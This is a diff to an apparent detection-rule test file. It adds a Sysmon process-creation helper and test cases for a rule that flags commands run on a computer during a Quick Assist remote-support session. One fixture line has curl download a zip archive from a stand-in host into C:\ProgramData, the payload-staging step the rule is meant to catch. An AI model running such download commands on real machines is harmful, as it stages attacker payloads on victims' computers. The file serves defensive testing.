@@ -129,6 +129,15 @@ def center(i, said="Failure", ip=IP):
             "serviceEventDetails": {"CredentialVerification": said}, "additionalEventData": {"CredentialType": "PASSWORD", "AuthWorkflowID": f"w-{i}"}}
 
 
+def started(image, cmd, at="10:00", pc="ws1"):
+    return {"TimeCreated": f"2026-09-01T{at}:00Z", "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1, "Computer": pc, "Image": image, "CommandLine": cmd,
+            "ParentImage": "C:\\Windows\\explorer.exe", "User": "CORP\\ann"}
+
+
+HELP = started("C:\\Program Files\\WindowsApps\\QuickAssist\\QuickAssist.exe", "QuickAssist.exe")
+FETCH = ("C:\\Windows\\System32\\curl.exe", "curl -o C:\\ProgramData\\a.zip https://files.example.net/a.zip")
+
+
 ANN, BOB, DAN = "ann@example.org", "bob@example.org", "dan@example.org"
 RULES = {
     "M365 Link Opened Before Defender Took the Mail Back": (
@@ -263,6 +272,11 @@ RULES = {
     "Many Wrong Passwords at AWS Identity Center From One Address": (
         [center(i) for i in range(10)],
         [[center(i, "Success") for i in range(10)], [center(i) for i in range(5)], [center(i, ip=f"192.0.2.{i + 1}") for i in range(10)]]),
+    "Commands on a Computer During a Quick Assist Session": (
+        [HELP, started(*FETCH, at="10:06")],
+        [[HELP, started(*FETCH, at="10:06", pc="ws2")],                      # another computer
+         [started(*FETCH, at="09:50"), HELP],                                # before the session
+         [HELP, started("C:\\Windows\\System32\\cmd.exe", "cmd.exe /c ipconfig", at="10:06")]]),
 }
 
 
